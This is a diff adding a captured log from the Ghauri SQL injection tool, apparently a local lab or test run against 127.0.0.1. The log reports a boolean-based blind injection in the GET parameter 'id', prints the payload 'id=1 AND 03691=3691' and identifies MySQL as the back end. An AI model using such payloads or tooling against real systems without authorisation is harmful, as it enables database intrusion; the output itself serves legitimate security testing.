@@ -1,0 +1,40 @@
+
+
+  ________.__                        .__  {1.4.3}
+ /  _____/|  |__ _____   __ _________|__|
+/   \  ___|  |  \\__  \ |  |  \_  __ \  |
+\    \_\  \   Y  \/ __ \|  |  /|  | \/  |
+ \______  /___|  (____  /____/ |__|  |__|
+        \/     \/     \/         https://github.com/r0oth3x49
+                                 An advanced SQL injection detection & exploitation tool.
+  
+
+
+[*] starting @ 09:00:37 /2026-11-27/
+
+[09:00:37] [INFO] flushing session file
+[09:00:37] [INFO] testing connection to the target URL
+[09:00:37] [INFO] testing if the target URL content is stable
+[09:00:37] [INFO] target URL content is stable
+[09:00:37] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[09:00:37] [INFO] testing for SQL injection on GET parameter 'id'
+[09:00:37] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:00:44] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable
+[09:00:44] [INFO] checking if the injection point on GET parameter 'id' is a false positive
+GET parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+
+Ghauri identified the following injection point(s) with a total of 15 HTTP(s) requests:
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1 AND 03691=3691
+---
+[09:00:49] [INFO] testing MySQL
+[09:00:49] [INFO] confirming MySQL
+[09:00:49] [INFO] the back-end DBMS is MySQL
+
+[09:00:49] [INFO] fetched data logged to text files under '/home/kali/.ghauri/127.0.0.1'
+
+[*] ending @ 09:00:49 /2026-11-27/
+
